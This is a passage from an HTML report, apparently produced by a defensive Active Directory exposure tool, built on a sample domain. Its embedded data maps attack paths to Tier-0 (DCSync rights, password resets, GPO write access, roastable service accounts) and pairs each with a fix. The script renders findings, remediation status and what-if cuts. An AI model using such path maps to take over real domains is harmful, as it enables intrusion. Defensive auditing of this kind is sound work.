"MemberOf:DESKTOP TEAM->IT-SUPPORT", "effort": "Medium", "effort_reason": "DESKTOP TEAM loses everything IT-SUPPORT grants, not just this route; check they don't need it.", "effort_rule": "effort.membership", "xi": 19}, {"from": "SVC-BACKUP@LUXOR.LAB", "to": "LUXOR.LAB", "type": "DCSync", "detail": "replicate domain secrets", "trust": "observed", "fix": "Remove replication rights (Get-Changes / Get-Changes-All) from SVC-BACKUP.", "kind": "permission", "affects": ["SVC-BACKUP@LUXOR.LAB"], "loses": ["replicate domain secrets (DCSync)"], "effect": "SVC-BACKUP loses only this right: replicate domain secrets (DCSync).", "note": "", "users_cut_off": 14, "users_after": 50, "id": "DCSync:SVC-BACKUP->LUXOR.LAB", "effort": "Medium", "effort_reason": "SVC-BACKUP is a service account: check nothing it runs needs replication, then remove it.", "effort_rule": "effort.service_account", "xi": 84}, {"from": "HELPDESK@LUXOR.LAB", "to": "SVC-BACKUP@LUXOR.LAB", "type": "ForceChangePassword", "detail": "reset password", "trust": "observed", "fix": "Remove the password-reset right HELPDESK holds on SVC-BACKUP.", "kind": "permission", "affects": ["AMIRA.FATHY@LUXOR.LAB", "BASMA.NAGUIB@LUXOR.LAB", "DALIA.ABBAS@LUXOR.LAB", "DALIA.MANSOUR@LUXOR.LAB", "LAILA.AZIZ@LUXOR.LAB", "MONA.SABER@LUXOR.LAB", "RAMI.GHALI@LUXOR.LAB", "RAMI.HAMED@LUXOR.LAB", "RAMI.QASIM@LUXOR.LAB", "SALMA.ABBAS@LUXOR.LAB", "TAREK.KAMEL@LUXOR.LAB", "WALEED.SHARAF@LUXOR.LAB", "YARA.GHALI@LUXOR.LAB", "ZEYAD.GHALI@LUXOR.LAB"], "loses": ["reset SVC-BACKUP's password"], "effect": "HELPDESK's 14 members (AMIRA.FATHY, BASMA.NAGUIB, DALIA.ABBAS, DALIA.MANSOUR +10 more) lose only this right: reset SVC-BACKUP's password.", "note": "", "users_cut_off": 13, "users_after": 51, "id": "ForceChangePassword:HELPDESK->SVC-BACKUP", "effort": "Low", "effort_reason": "Remove one permission HELPDESK holds on SVC-BACKUP; nothing else depends on it.", "effort_rule": "effort.permission", "xi": 29}, {"from": "GPO-EDITORS@LUXOR.LAB", "to": "DC SECURITY BASELINE@LUXOR.LAB", "type": "ACL", "detail": "genericwrite → object takeover", "trust": "observed", "fix": "Remove the GenericWrite permission GPO-EDITORS holds on DC SECURITY BASELINE.", "kind": "permission", "affects": ["JANA.LABIB@LUXOR.LAB", "RAMI.TAWFIK@LUXOR.LAB", "SVC-REPORTS@LUXOR.LAB", "ZEYAD.BADAWI@LUXOR.LAB"], "loses": ["GenericWrite over DC SECURITY BASELINE"], "effect": "GPO-EDITORS's 4 members (JANA.LABIB, RAMI.TAWFIK, SVC-REPORTS, ZEYAD.BADAWI) lose only this right: GenericWrite over DC SECURITY BASELINE.", "note": "", "users_cut_off": 4, "users_after": 60, "id": "ACL:genericwrite:GPO-EDITORS->DC SECURITY BASELINE", "effort": "Low", "effort_reason": "Remove one permission GPO-EDITORS holds on DC SECURITY BASELINE; nothing else depends on it.", "effort_rule": "effort.permission", "xi": 26}, {"from": "ADAM.WAHBA@LUXOR.LAB", "to": "SERVER-OPS@LUXOR.LAB", "type": "MemberOf", "detail": "member of group", "trust": "observed", "fix": "Remove ADAM.WAHBA from SERVER-OPS.", "kind": "membership", "affects": ["ADAM.WAHBA@LUXOR.LAB"], "loses": ["GenericAll over APPLICATIONS", "local admin on PRINT01.LUXOR.LAB"], "effect": "ADAM.WAHBA loses everything SERVER-OPS grants: GenericAll over APPLICATIONS, local admin on PRINT01.LUXOR.LAB.", "note": "Anything SERVER-OPS grants outside Active Directory (file shares, apps) isn't in the data and would be lost too.", "users_cut_off": 1, "users_after": 63, "id": "MemberOf:ADAM.WAHBA->SERVER-OPS", "effort": "Medium", "effort_reason": "ADAM.WAHBA loses everything SERVER-OPS grants, not just this route; check they don't need it.", "effort_rule": "effort.membership", "xi": 0}], "targets": ["Tier-0"], "modeled": ["group membership", "ACL takeover (GenericAll, GenericWrite, WriteDacl, WriteOwner, Owns, AllExtendedRights, AddKeyCredentialLink, WriteSPN)", "password reset", "add member", "local admin", "sessions", "DCSync", "unconstrained, constrained and resource-based delegation", "SID history", "LAPS and gMSA password readers", "GPOs applied through OU links", "control of an OU and what is inside it", "ADCS ESC1, ESC2, ESC3, ESC4, ESC6, ESC7, ESC8, ESC11, ESC15 (Certipy)"], "not_modeled": ["Kerberoastable and AS-REP roastable accounts (they need a crackable password; shown separately as \"if cracked\")", "ADCS ESC5, ESC9, ESC10, ESC12, ESC13, ESC14, ESC16", "domain and forest trusts", "GPO security filtering and WMI filters", "credentials outside Active Directory (scripts, shares, vaults)", "sessions not seen at collection time"]}, "xg": {"nodes": ["ADAM.WAHBA@LUXOR.LAB", "ADM-KARIM@LUXOR.LAB", "ADM-NOUR@LUXOR.LAB", "ADM-OLD@LUXOR.LAB", "ADMINISTRATOR@LUXOR.LAB", "ADMINISTRATORS@LUXOR.LAB", "AMIRA.AZIZ@LUXOR.LAB", "AMIRA.ELSAYED@LUXOR.LAB", "AMIRA.FATHY@LUXOR.LAB", "AMIRA.QASIM@LUXOR.LAB", "AMIRA.WAHBA@LUXOR.LAB", "APP01.LUXOR.LAB", "APPLICATIONS@LUXOR.LAB", "BASMA.DARWISH@LUXOR.LAB", "BASMA.NAGUIB@LUXOR.LAB", "DALIA.ABBAS@LUXOR.LAB", "DALIA.AZIZ@LUXOR.LAB", "DALIA.ELSAYED@LUXOR.LAB", "DALIA.MANSOUR@LUXOR.LAB", "DALIA.QASIM@LUXOR.LAB", "DALIA.WAHBA@LUXOR.LAB", "DALIA.ZAHRAN@LUXOR.LAB", "DC SECURITY BASELINE@LUXOR.LAB", "DC01.LUXOR.LAB", "DC02.LUXOR.LAB", "DESKTOP TEAM@LUXOR.LAB", "DOMAIN ADMINS@LUXOR.LAB", "DOMAIN CONTROLLERS@LUXOR.LAB", "EMAD.LABIB@LUXOR.LAB", "EMAD.MANSOUR@LUXOR.LAB", "EMAD.YASSIN@LUXOR.LAB", "ENTERPRISE ADMINS@LUXOR.LAB", "FARAH.ZAHRAN@LUXOR.LAB", "GAMAL.HABIB@LUXOR.LAB", "GAMAL.ZAHRAN@LUXOR.LAB", "GPO-EDITORS@LUXOR.LAB", "HANA.ABBAS@LUXOR.LAB", "HANA.QASIM@LUXOR.LAB", "HELPDESK@LUXOR.LAB", "IMAN.GHALI@LUXOR.LAB", "IMAN.HAMED@LUXOR.LAB", "IMAN.SABER@LUXOR.LAB", "IMAN.SHARAF@LUXOR.LAB", "IT-SUPPORT@LUXOR.LAB", "JANA.LABIB@LUXOR.LAB", "JANA.WAHBA@LUXOR.LAB", "KARIM.ABBAS@LUXOR.LAB", "KARIM.FATHY@LUXOR.LAB", "KARIM.QASIM@LUXOR.LAB", "KARIM.RIZK@LUXOR.LAB", "KARIM.SABER@LUXOR.LAB", "KRBTGT@LUXOR.LAB", "LAILA.ASHOUR@LUXOR.LAB", "LAILA.AZIZ@LUXOR.LAB", "LAILA.RIZK@LUXOR.LAB", "LUXOR.LAB", "MONA.ELSAYED@LUXOR.LAB", "MONA.HABIB@LUXOR.LAB", "MONA.SABER@LUXOR.LAB", "NADIA.WAHBA@LUXOR.LAB", "NOUR.FATHY@LUXOR.LAB", "NOUR.QASIM@LUXOR.LAB", "NOUR.RIZK@LUXOR.LAB", "PRINT01.LUXOR.LAB", "RAMI.GHALI@LUXOR.LAB", "RAMI.HAMED@LUXOR.LAB", "RAMI.QASIM@LUXOR.LAB", "RAMI.TAWFIK@LUXOR.LAB", "SALMA.ABBAS@LUXOR.LAB", "SERVER-OPS@LUXOR.LAB", "SQL01.LUXOR.LAB", "SVC-BACKUP@LUXOR.LAB", "SVC-REPORTS@LUXOR.LAB", "SVC-SCCM@LUXOR.LAB", "TAREK.AZIZ@LUXOR.LAB", "TAREK.IBRAHIM@LUXOR.LAB", "TAREK.KAMEL@LUXOR.LAB", "TAREK.LABIB@LUXOR.LAB", "WALEED.ABBAS@LUXOR.LAB", "WALEED.HAMED@LUXOR.LAB", "WALEED.OSMAN@LUXOR.LAB", "WALEED.RIZK@LUXOR.LAB", "WALEED.SHARAF@LUXOR.LAB", "WORKSTATION SETTINGS@LUXOR.LAB", "WS-0014.LUXOR.LAB", "WS-0015.LUXOR.LAB", "WS-0016.LUXOR.LAB", "WS-0017.LUXOR.LAB", "WS-0018.LUXOR.LAB", "WS-0019.LUXOR.LAB", "WS-0020.LUXOR.LAB", "WS-0021.LUXOR.LAB", "WS-0022.LUXOR.LAB", "WS-0023.LUXOR.LAB", "WS-0024.LUXOR.LAB", "WS-0025.LUXOR.LAB", "WS-0026.LUXOR.LAB", "WS-0027.LUXOR.LAB", "WS-0028.LUXOR.LAB", "WS-0029.LUXOR.LAB", "WS-0030.LUXOR.LAB", "WS-0031.LUXOR.LAB", "WS-0032.LUXOR.LAB", "WS-0034.LUXOR.LAB", "WS-0035.LUXOR.LAB", "WS-0036.LUXOR.LAB", "WS-0037.LUXOR.LAB", "WS-0042.LUXOR.LAB", "YARA.GHALI@LUXOR.LAB", "YARA.LABIB@LUXOR.LAB", "YARA.MANSOUR@LUXOR.LAB", "YARA.SHARAF@LUXOR.LAB", "YARA.TAWFIK@LUXOR.LAB", "ZEYAD.BADAWI@LUXOR.LAB", "ZEYAD.GHALI@LUXOR.LAB"], "goals": [1, 2, 3, 4, 5, 23, 24, 26, 27, 31, 51, 55, 73, 77], "broad": [], "pop": [0, 6, 7, 9, 10, 13, 14, 15, 16, 17, 18, 19, 20, 21, 28, 29, 30, 32, 33, 34, 36, 37, 39, 40, 41, 42, 44, 45, 46, 47, 48, 49, 50, 52, 53, 54, 56, 57, 58, 59, 60, 61, 62, 64, 65, 66, 67, 68, 71, 72, 74, 76, 78, 79, 80, 81, 82, 108, 109, 110, 111, 112, 113, 114], "total": 457, "edges": [[0, 69, 1], [6, 25, 1], [7, 43, 1], [8, 38, 1], [9, 69, 1], [10, 43, 1], [11, 1, 1], [12, 11, 0], [13, 69, 1], [14, 38, 1], [15, 38, 1], [16, 43, 1], [17, 25, 1], [18, 38, 1], [19, 25, 1], [20, 43, 1], [21, 43, 1], [22, 23, 0], [22, 24, 0], [25, 43, 1], [28, 69, 1], [29, 43, 1], [30, 43, 1], [32, 25, 1], [33, 43, 1], [34, 25, 1], [35, 22, 1], [36, 25, 1], [37, 25, 1], [38, 71, 1], [39, 25, 1], [40, 25, 1], [41, 25, 1], [42, 25, 1], [43, 84, 1], [43, 85, 1], [43, 86, 1], [43, 87, 1], [43, 88, 1], [43, 89, 1], [43, 90, 1], [43, 91, 1], [43, 92, 1], [43, 93, 1], [43, 94, 1], [43, 95, 1], [43, 96, 1], [43, 97, 1], [43, 98, 1], [43, 99, 1], [43, 100, 1], [43, 101, 1], [43, 102, 1], [43, 103, 1], [43, 104, 1], [43, 105, 1], [43, 106, 1], [43, 107, 1], [44, 35, 1], [45, 43, 1], [46, 25, 1], [47, 25, 1], [48, 43, 1], [49, 69, 1], [50, 43, 1], [52, 25, 1], [53, 38, 1], [54, 25, 1], [56, 69, 1], [57, 43, 1], [58, 38, 1], [59, 69, 1], [60, 25, 1], [61, 25, 1], [62, 25, 1], [63, 55, 1], [64, 38, 1], [65, 38, 1], [66, 38, 1], [67, 35, 1], [68, 38, 1], [69, 12, 1], [69, 63, 1], [70, 72, 1], [71, 55, 1], [72, 35, 1], [74, 25, 1], [75, 25, 1], [76, 38, 1], [78, 25, 1], [79, 69, 1], [80, 25, 1], [81, 25, 1], [82, 38, 1], [83, 84, 0], [83, 85, 0], [83, 86, 0], [83, 87, 0], [83, 88, 0], [83, 89, 0], [83, 90, 0], [83, 91, 0], [83, 92, 0], [83, 93, 0], [83, 94, 0], [83, 95, 0], [83, 96, 0], [83, 97, 0], [83, 98, 0], [83, 99, 0], [83, 100, 0], [83, 101, 0], [83, 102, 0], [83, 103, 0], [83, 104, 0], [83, 105, 0], [83, 106, 0], [83, 107, 0], [84, 65, 1], [85, 68, 1], [86, 15, 1], [87, 14, 1], [88, 34, 1], [89, 42, 1], [90, 60, 1], [91, 80, 1], [92, 37, 1], [93, 75, 1], [94, 61, 1], [95, 54, 1], [96, 40, 1], [97, 57, 1], [98, 10, 1], [99, 50, 1], [100, 45, 1], [101, 48, 1], [102, 29, 1], [103, 0, 1], [104, 59, 1], [105, 111, 1], [106, 113, 1], [107, 2, 1], [108, 38, 1], [109, 25, 1], [110, 25, 1], [111, 69, 1], [112, 25, 1], [113, 35, 1], [114, 38, 1]]}, "cracked": {"summary": "3 roastable accounts lead to Tier-0. Any domain user can request the ticket, so one cracked password exposes all 457 users. 1 of them stays one password away even after the exposure plan is applied.", "total": 3, "accounts": [{"account": "SVC-SCCM@LUXOR.LAB", "how": ["kerberoast"], "tier0": true, "reaches_target": true, "hops": 0, "route": [], "after_plan": true, "password_set": "2017-05-08", "password_age_days": 3494, "never_expires": true, "rc4": true, "facts": ["password is 9 years old", "never expires", "RC4 allowed"], "requested_by": "any domain user", "fix": "Remove SVC-SCCM from DOMAIN ADMINS and give it only the rights its service needs (test with the service owner first). Then clear its adminCount, which Active Directory leaves set. Move SVC-SCCM to a group Managed Service Account, or set a random password of 25 or more characters. Remove the SPN if nothing uses it.", "node": 73}, {"account": "SVC-REPORTS@LUXOR.LAB", "how": ["kerberoast"], "tier0": false, "reaches_target": true, "hops": 3, "route": [{"id": "MemberOf:SVC-REPORTS->GPO-EDITORS", "from": "SVC-REPORTS@LUXOR.LAB", "to": "GPO-EDITORS@LUXOR.LAB", "type": "MemberOf", "detail": "member of group", "trust": "observed", "kind": "control", "evidence": [], "fix": "Remove SVC-REPORTS from GPO-EDITORS."}, {"id": "ACL:genericwrite:GPO-EDITORS->DC SECURITY BASELINE", "from": "GPO-EDITORS@LUXOR.LAB", "to": "DC SECURITY BASELINE@LUXOR.LAB", "type": "ACL", "detail": "genericwrite → object takeover", "trust": "observed", "kind": "control", "evidence": [], "fix": "Remove the GenericWrite permission GPO-EDITORS holds on DC SECURITY BASELINE."}, {"id": "GPLink:DC SECURITY BASELINE->DC01.LUXOR.LAB", "from": "DC SECURITY BASELINE@LUXOR.LAB", "to": "DC01.LUXOR.LAB", "type": "GPLink", "detail": "GPO linked to DOMAIN CONTROLLERS (OU) applies to it", "trust": "inferred", "kind": "policy", "evidence": [], "fix": "Restrict who can edit DC SECURITY BASELINE, or unlink it from DC01.LUXOR.LAB's OU."}], "after_plan": false, "password_set": "2020-11-02", "password_age_days": 2220, "never_expires": true, "rc4": null, "facts": ["password is 6 years old", "never expires"], "requested_by": "any domain user", "fix": "Move SVC-REPORTS to a group Managed Service Account, or set a random password of 25 or more characters. Remove the SPN if nothing uses it.", "node": 72}, {"account": "DALIA.ELSAYED@LUXOR.LAB", "how": ["asrep"], "tier0": false, "reaches_target": true, "hops": 4, "route": [{"id": "MemberOf:DALIA.ELSAYED->DESKTOP TEAM", "from": "DALIA.ELSAYED@LUXOR.LAB", "to": "DESKTOP TEAM@LUXOR.LAB", "type": "MemberOf", "detail": "member of group", "trust": "observed", "kind": "control", "evidence": [], "fix": "Remove DALIA.ELSAYED from DESKTOP TEAM."}, {"id": "MemberOf:DESKTOP TEAM->IT-SUPPORT", "from": "DESKTOP TEAM@LUXOR.LAB", "to": "IT-SUPPORT@LUXOR.LAB", "type": "MemberOf", "detail": "member of group", "trust": "observed", "kind": "control", "evidence": [], "fix": "Remove DESKTOP TEAM from IT-SUPPORT."}, {"id": "AdminTo:IT-SUPPORT->WS-0042.LUXOR.LAB", "from": "IT-SUPPORT@LUXOR.LAB", "to": "WS-0042.LUXOR.LAB", "type": "AdminTo", "detail": "local administrator", "trust": "observed", "kind": "control", "evidence": [], "fix": "Remove IT-SUPPORT from the local Administrators group on WS-0042.LUXOR.LAB (use Windows LAPS for local admin)."}, {"id": "HasSession:WS-0042.LUXOR.LAB->ADM-NOUR", "from": "WS-0042.LUXOR.LAB", "to": "ADM-NOUR@LUXOR.LAB", "type": "HasSession", "detail": "credentials in memory", "trust": "observed", "kind": "control", "evidence": [], "fix": "Keep ADM-NOUR off WS-0042.LUXOR.LAB: Tier-0 accounts should only sign in to Tier-0 systems."}], "after_plan": false, "password_set": "2026-11-26", "password_age_days": 5, "never_expires": false, "rc4": null, "facts": ["password is 5 days old"], "requested_by": "anyone who can reach a domain controller", "fix": "Turn Kerberos pre-authentication back on for DALIA.ELSAYED, then change its password.", "node": 17}]}, "history": [{"date": "2026-09-01", "users_total": 457, "users_exposed": 457, "percent": 100.0, "findings": 16, "critical": 4, "high": 10, "quick_wins": 3, "crackable": 3, "id": "cbb1d0979a14", "name": "Sample domain, September"}, {"date": "2026-12-01", "users_total": 457, "users_exposed": 64, "percent": 14.0, "findings": 16, "critical": 3, "high": 11, "quick_wins": 4, "crackable": 3, "id": "a80640984026", "name": "Sample domain, December"}], "plans": [], "keep": [], "default_view": "overview"}</script>
+<script>
+"use strict";
+var D = JSON.parse(document.getElementById("data").textContent);
+var SEV = ["CRITICAL","HIGH","MEDIUM","LOW","INFO"];
+var SEVC = {CRITICAL:"var(--crit)",HIGH:"var(--high)",MEDIUM:"var(--med)",LOW:"var(--low)",INFO:"var(--info)"};
+var VIEWS = ["overview","paths","findings"];
+var G = D.graph;
+var S = {route: D.paths.length ? 0 : -1, edge: null, node: null, plan: 0};
+var F = {sev: "ALL", q: "", open: {}, sortK: "severity", sortDir: 1, qw: false, st: "ALL"};
+
+// ── Remediation status: saved in this browser, exported/imported to share ──
+// Every storage access is inside try/catch: if the browser blocks storage the
+// page still works, and changes last until it is closed (Export keeps them).
+var STATUSES = ["open","in_progress","fixed","accepted_risk","false_positive"];
+var SLABEL = {open:"Open",in_progress:"In progress",fixed:"Fixed",accepted_risk:"Accepted risk",false_positive:"False positive"};
+var SKEY = "horuseye-status:" + String((D.meta && D.meta.domain) || "report");
+var STORE_OK = true, ST = {};
+function stRead(){try{var raw=window.localStorage.getItem(SKEY);return raw?JSON.parse(raw):null;}catch(e){STORE_OK=false;return null;}}
+function stWrite(){try{window.localStorage.setItem(SKEY,JSON.stringify(stDoc()));}catch(e){STORE_OK=false;}}
+// Keep only ids, status, notes and dates from a horuseye.status/1 document.
+function stClean(doc){
+  if(!doc||doc.schema!=="horuseye.status/1"||!doc.findings||typeof doc.findings!=="object")return null;
+  var out={};
+  Object.keys(doc.findings).forEach(function(id){var e=doc.findings[id];
+    if(!/^[0-9a-f]{12}$/.test(id)||!e||STATUSES.indexOf(e.status)<0)return;
+    out[id]={status:e.status,notes:typeof e.notes==="string"?e.notes.slice(0,2000):"",
+      changed:(typeof e.changed==="string"&&/^\d{4}-\d{2}-\d{2}/.test(e.changed))?e.changed.slice(0,25):""};});
+  return out;
+}
+function stMergeIn(entries){var n=0;Object.keys(entries||{}).forEach(function(id){var a=ST[id],b=entries[id];
+  if(!a||(b.changed||"")>=(a.changed||"")){ST[id]=b;n++;}});return n;}
+function stDoc(){var out={};Object.keys(ST).sort().forEach(function(id){var e=ST[id];
+  if(e.status!=="open"||e.notes)out[id]={status:e.status,notes:e.notes,changed:e.changed};});
+  return {schema:"horuseye.status/1",findings:out};}
+function stOf(f){return ST[f.id]||{status:"open",notes:"",changed:""};}
+function stSet(id,patch){var e=ST[id]||{status:"open",notes:"",changed:""};
+  Object.keys(patch).forEach(function(k){e[k]=patch[k];});e.changed=new Date().toISOString().slice(0,10);ST[id]=e;stWrite();}
+function stExport(){var txt=JSON.stringify(stDoc(),null,2);
+  try{var a=document.createElement("a");a.href=URL.createObjectURL(new Blob([txt],{type:"application/json"}));
+    a.download="horuseye-status.json";document.body.appendChild(a);a.click();
+    setTimeout(function(){URL.revokeObjectURL(a.href);a.parentNode.removeChild(a);},0);}
+  catch(e){window.prompt("Copy your status file:",txt);}}
+function stImport(file){var r=new FileReader();r.onload=function(){var doc=null;try{doc=JSON.parse(r.result);}catch(e){}
+  var c=stClean(doc);if(!c){stNote("That file is not a horuseye.status/1 status file.");return;}
+  var n=stMergeIn(c);stWrite();renderFindings();stNote(plural(n,"status")+" imported.");};r.readAsText(file);}
+// Statuses merged by the CLI (--status) come first; newer browser edits win.
+D.findings.forEach(function(f){if(f.status&&(f.status!=="open"||f.notes))
+  ST[f.id]={status:f.status,notes:f.notes||"",changed:f.status_changed||""};});
+stMergeIn(stClean(stRead()));
+function effBadge(l){return l?'<span class="eff eff-'+esc(l)+'">'+esc(l)+'</span>':'';}
+function stBadge(s){return '<span class="stb st-'+esc(s)+'">'+esc(SLABEL[s]||s)+'</span>';}
+function firstFix(f){var o=(f.fix_options||[]).filter(function(x){return x.id;});return o.length?o[0].fix:((f.remediation||[])[0]||"");}
+var PL = D.plans || [];   // remediation options, each breaking every route
+var X = D.exposure, XG = D.xg, XC = {}, XR = null, XCUR = null, CK = D.cracked, XK = {};  // exposure + live what-if
+
+// ── Live what-if: re-run the reverse reachability search with cut edges ──────
+function xInit(){if(!XG)return;XR={};XG.edges.forEach(function(e,i){(XR[e[1]]=XR[e[1]]||[]).push(i);});}
+function xState(){
+  var seen={},q=[],h=0;
+  XG.goals.forEach(function(g){seen[g]=1;q.push(g);});
+  while(h<q.length){var L=XR[q[h++]]||[];
+    for(var j=0;j<L.length;j++){var i=L[j];if(XC[i])continue;var s=XG.edges[i][0];if(!seen[s]){seen[s]=1;q.push(s);}}}
+  // Assumed cracked: any domain user can request the ticket, so if the account
+  // still leads to a target, everyone does.
+  var via=(CK?CK.accounts:[]).filter(function(a,i){return XK[i]&&(a.tier0||(a.node!=null&&seen[a.node]));});
+  var all=via.length>0||XG.broad.some(function(b){return seen[b];}),names=[];
+  if(!all)XG.pop.forEach(function(p){if(seen[p])names.push(XG.nodes[p]);});
+  return {n:all?XG.total:names.length,all:all,names:names,via:via};
+}
+function xCuts(){return Object.keys(XC).filter(function(k){return XC[k];}).length;}
+function fmt(n){return Number(n).toLocaleString("en-US");}
+function pct(n){return XG&&XG.total?Math.round(1000*n/XG.total)/10:0;}
+function tween(el,from,to){
+  if(!el)return;var reduce=window.matchMedia&&matchMedia("(prefers-reduced-motion: reduce)").matches;
+  if(reduce||from===to){el.textContent=fmt(to);return;}
+  var t0=null,dur=650;function f(t){if(t0===null)t0=t;var k=Math.min(1,(t-t0)/dur),e=1-Math.pow(1-k,3);
+    el.textContent=fmt(Math.round(from+(to-from)*e));if(k<1)requestAnimationFrame(f);}
+  requestAnimationFrame(f);
+}
+function xToggle(i,on){if(i==null||!XG)return;XC[i]=(on===undefined?!XC[i]:on);xRender();
+  if($("v-paths")&&$("v-paths").classList.contains("active")){drawGraph();renderInspector();}}
+function xRender(){
+  if(!XG||!$("xnum"))return;
+  var st=xState(),n=st.n,p=pct(n),zero=n===0,cuts=xCuts();
+  tween($("xnum"),XCUR===null?n:XCUR,n);XCUR=n;
+  $("xnum").classList.toggle("zero",zero);
+  $("xpct").textContent=p+"%";
+  var bar=$("xbarfill");bar.style.width=p+"%";bar.classList.toggle("zero",zero);
+  $("xstill").innerHTML=zero?(cuts?'✓ No user has a route left in the imported graph.':'No enabled user has a route in the imported data.')
+    :(st.via.length?'Assuming '+esc(st.via.map(function(a){return short(a.account);}).join(", "))+(st.via.length===1?' is':' are')+' cracked: any domain user can request the ticket, so every user is exposed.'
+      :st.all?'Every user is '+(cuts?'still ':'')+'exposed through '+esc(X.via_broad_groups.join(", ")||"a group every user is in")+'.'
+      :'Still exposed: '+esc(st.names.slice(0,6).map(short).join(", "))+(st.names.length>6?' +'+fmt(st.names.length-6)+' more':''));
+  $("xcuts").textContent=cuts?plural(cuts,"change")+" applied (what-if)":"";
+  $("xreset").style.display=cuts||Object.keys(XK).some(function(k){return XK[k];})?"":"none";
+  each("[data-ck]",function(li){var i=li.getAttribute("data-ck"),on=!!XK[i];li.classList.toggle("on",on);
+    var b=li.querySelector(".xtog");if(b)b.textContent=on?"↺ Not cracked":"🔓 Assume cracked";});
+  each("[data-xi]",function(li){var i=li.getAttribute("data-xi");li.classList.toggle("on",!!XC[i]);
+    var b=li.querySelector(".xtog");if(b)b.textContent=XC[i]?"✓ Undo":"✂ Apply";});
+  var m=$("xmini");if(m)m.innerHTML='Exposure <b class="'+(zero?"zero":"")+'">'+p+'%</b>'+(cuts?' <span class="muted">('+plural(cuts,"cut")+', from '+X.percent+'%)</span>':'');
+}
+
+function sameEdge(c,e){return c.from===e.from&&c.to===e.to&&c.type===e.type&&(c.detail||"")===(e.detail||"");}
+function edgeOf(c){for(var i=0;i<G.edges.length;i++)if(sameEdge(c,G.edges[i]))return G.edges[i];return null;}
+// Edges the selected option cuts; without options, the structural choke points.
+function isCut(e){if(!PL.length)return e.choke;var p=PL[S.plan]||PL[0];
+  return p.changes.some(function(c){return sameEdge(c,e);});}
+
+function esc(s){s=(s==null?"":String(s));return s.replace(/[&<>"']/g,function(c){
+  return {"&":"&amp;","<":"&lt;",">":"&gt;","\"":"&quot;","'":"&#39;"}[c];});}
+function $(id){return document.getElementById(id);}
+function each(sel,fn){Array.prototype.forEach.call(document.querySelectorAll(sel),fn);}
+function short(s){s=s||"";var m=/^(APP|VANTAGE):(.+)$/i.exec(s);if(m)return m[2];
+  var i=s.indexOf("@");return i>0?s.slice(0,i):s;}
+function plural(n,w){return n+" "+w+(n===1?"":"s");}
+function pill(s){s=s||"INFO";return '<span class="pill sev-'+s+'">'+s+'</span>';}
+function bySev(a,b){return SEV.indexOf(a.severity||"INFO")-SEV.indexOf(b.severity||"INFO");}
+function uniq(a){var o=[];a.forEach(function(x){if(o.indexOf(x)<0)o.push(x);});return o;}
+
+var ICON = {user:"👤",group:"👥",computer:"🖥️",domain:"🏛️",principal:"🔑",webapp:"🌐",vantage:"🧪",gpo:"📜"};
+var TYPE = {user:"User",group:"Group",computer:"Computer",domain:"Domain",principal:"Principal",
+  webapp:"Web app",vantage:"Assessment vantage",gpo:"GPO"};
+var RIGHTS = {genericall:"GenericAll",genericwrite:"GenericWrite",writedacl:"WriteDacl",
+  writeowner:"WriteOwner",owns:"Owns",allextendedrights:"AllExtendedRights",
+  addkeycredentiallink:"AddKeyCredentialLink",writespn:"WriteSPN",
+  addallowedtoact:"AddAllowedToAct",writeaccountrestrictions:"WriteAccountRestrictions"};
+var ELABEL = {MemberOf:"Member of",AdminTo:"Admin to",HasSession:"Has session",
+  ForceChangePassword:"Reset password",AddMember:"Add member",DCSync:"DCSync",
+  Unconstrained:"Unconstrained deleg.",ConstrainedDeleg:"Constrained deleg.",
+  Reaches:"Reaches",ExecutesAs:"Acts as",AllowedToAct:"RBCD",HasSIDHistory:"SID history",
+  ReadLAPSPassword:"Reads LAPS",ReadGMSAPassword:"Reads gMSA",GPLink:"GPO applies",Contains:"Contains"};
+function trustTag(t){return t==="validated"?'<span class="tag green">validated</span>'
+  :(t&&t!=="observed"?'<span class="tag amber">'+esc(t.replace("_"," "))+'</span>':'');}
+function edgeLabel(e){
+  if(e.type==="ACL"){var r=String(e.detail||"").split(" ")[0];return RIGHTS[r]||r||"ACL";}
+  if(e.type==="ADCS")return "ADCS "+String(e.detail||"").split(" ")[0];
+  return ELABEL[e.type]||e.type;
+}
+function explain(e){
+  var a="<b>"+esc(short(e.from))+"</b>", b="<b>"+esc(short(e.to))+"</b>";
+  switch(e.type){
+    case "MemberOf": return a+" is a member of "+b+" and inherits all of its rights.";
+    case "AdminTo": return a+" is a local administrator on "+b+".";
+    case "HasSession": return b+" is signed in to "+a+", so their credentials are in memory there.";
+    case "ForceChangePassword": return a+" can reset "+b+"'s password without knowing the current one.";
+    case "AddMember": return a+" can add members to "+b+", including itself.";
+    case "ACL": return a+" holds <b>"+esc(edgeLabel(e))+"</b> over "+b+", enough to take control of it.";
+    case "DCSync": return a+" can replicate secrets from the domain controllers, including the krbtgt hash.";
+    case "Unconstrained": return a+" is trusted for unconstrained delegation: if a domain controller is made to authenticate to it, the DC's ticket can be captured.";
+    case "ConstrainedDeleg": return a+" can impersonate users to services on "+b+" (S4U delegation).";
+    case "Reaches": return b+" answered requests from "+a+". Reaching an app does not mean controlling it.";
+    case "ExecutesAs": return "Through "+a+", an attacker can act with "+b+"'s privileges.";
+    case "AllowedToAct": return b+" already trusts "+a+" for resource-based delegation: "+a+" can impersonate any user to it (S4U).";
+    case "HasSIDHistory": return a+" carries "+b+"'s SID in its SID history, so it already holds "+b+"'s rights.";
+    case "ReadLAPSPassword": return a+" can read the local administrator password of "+b+" (LAPS).";
+    case "ReadGMSAPassword": return a+" can retrieve the managed password of "+b+".";
+    case "Contains": return b+" is inside "+a+": a permission set on "+a+" is inherited by it, unless its inheritance is turned off.";
+    case "GPLink": return "The GPO "+a+" applies to "+b+": whoever can edit the GPO can run code on it. Security filtering isn't in the data.";
+    case "ADCS": var d=String(e.detail||""),i=d.indexOf(":");
+      return a+" can abuse certificate services ("+esc(i>0?d.slice(0,i):"ADCS")+"): "+esc(i>0?d.slice(i+1).trim():d)+".";
+  }
+  return a+" → "+b+" ("+esc(e.type)+").";
+}
+function fixText(e){
+  if(e.fix)return e.fix;                 // the engine's own wording, when it sent one
+  var a=short(e.from), b=short(e.to);
+  switch(e.type){
+    case "MemberOf": return "Remove "+a+" from "+b+".";
+    case "AdminTo": return "Remove "+a+" from the local Administrators group on "+b+" (use Windows LAPS for local admin).";
+    case "HasSession": return "Keep "+b+" off "+a+": Tier-0 accounts should only sign in to Tier-0 systems.";
+    case "ForceChangePassword": return "Remove the password-reset right "+a+" holds on "+b+".";
+    case "AddMember": return "Remove "+a+"'s right to change the membership of "+b+".";
+    case "ACL": return "Remove the "+edgeLabel(e)+" permission "+a+" holds on "+b+".";
+    case "DCSync": return "Remove replication rights (Get-Changes / Get-Changes-All) from "+a+".";
